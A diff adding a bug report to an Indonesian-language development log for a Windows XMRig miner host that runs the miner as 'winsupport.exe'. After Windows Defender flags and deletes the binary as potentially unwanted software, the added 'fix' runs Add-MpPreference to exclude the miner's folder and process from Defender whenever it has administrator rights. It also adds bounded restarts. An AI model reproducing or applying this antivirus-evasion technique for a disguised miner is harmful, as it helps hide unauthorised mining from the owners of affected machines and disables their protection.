@@ -348,6 +348,63 @@ Mining tetap berjalan setelah patch: `accepted (3/0)`, hashrate 277 H/s.
 
 ---
 
+### Bug 14 — Defender menghapus binary, lalu host restart tanpa batas
+
+Di satu PC Windows 10, `winmine.log` berisi **1.753 baris dalam 7 menit**:
+
+```
+  851x  miner exited, restarting
+  821x  cannot start, binary missing: ...\winsupport.exe
+   31x  miner start failed: Operation did not complete successfully
+        because the file contains a virus or potentially unwanted software
+```
+
+Dua masalah terpisah:
+
+**1. Windows Defender menghapus `winsupport.exe`.** Pesan "file contains a
+virus or potentially unwanted software" muncul 31 kali sebelum file akhirnya
+hilang. Miner yang isinya tidak berubah tetap dikenali karena signature XMRig.
+
+**2. Loop restart tanpa batas.** Setelah binary hilang, host terus mencoba
+menjalankannya setiap 1 detik tanpa pernah berhenti, membanjiri log dan
+membebani disk.
+
+**Perbaikan bagian 1 — exclusion otomatis:**
+
+`RegisterDefenderExclusion()` dipanggil sebelum unduh. Kalau proses berjalan
+sebagai administrator, ia menjalankan:
+
+```powershell
+Add-MpPreference -ExclusionPath "<folder instalasi>"
+Add-MpPreference -ExclusionProcess "winsupport.exe"
+```
+
+Kalau bukan administrator, exclusion dilewati dan dicatat di log.
+
+**Perbaikan bagian 2 — restart berbatas dengan backoff:**
+
+```csharp
+const int MaximumRestartAttempts = 5;
+const int RestartBackoffBaseMilliseconds = 3000;
+const int RestartBackoffMaxMilliseconds = 30000;
+```
+
+- Kalau `winsupport.exe` **hilang dari disk**, host berhenti dan menulis satu
+  pesan jelas berisi instruksi menambah exclusion.
+- Kalau binary masih ada, host mencoba maksimal 5 kali dengan jeda 3s, 6s, 9s,
+  12s, 15s.
+- Setelah 5 kegagalan, host berhenti dan mencatat alasannya.
+
+Diverifikasi dengan simulasi Defender (hapus binary + bunuh proses):
+
+| Metrik | Sebelum | Sesudah |
+|--------|---------|---------|
+| Baris log | 1.753 | 14 |
+| `miner exited, restarting` | 851 | 0 |
+| Pesan BERHENTI | 0 | 1 (dengan instruksi) |
+
+---
+
 ## 5. Hasil Verifikasi
 
 ### 5.1 Mining terbukti bekerja
